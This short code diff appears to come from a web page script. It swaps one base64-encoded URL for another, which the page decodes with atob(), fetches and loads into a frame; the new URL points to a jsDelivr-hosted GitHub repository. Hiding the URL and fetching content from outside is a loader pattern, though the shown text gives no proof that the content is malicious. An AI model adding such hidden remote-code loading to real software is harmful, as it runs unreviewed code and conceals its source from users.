@@ -25,7 +25,7 @@
           window.addEventListener('resize', size);
           (async () => {
             try {
-              const url = atob("aHR0cHM6Ly91bnBrZy5jb20vZG9nbWFucy1hZnRlcmdsb3dAbGF0ZXN0L2luZGV4Lmh0bWw/dD0=") + Date.now();
+              const url = atob("aHR0cHM6Ly9jZG4uanNkZWxpdnIubmV0L2doL3NhaWR6YWMyMDAwMi9BZnRlcmdsb3ctU1JDQG1haW4vaW5kZXguaHRtbD90PQ==") + Date.now();
               const res = await fetch(url);
               const text = await res.text();
               const frame = document.getElementById('fm');
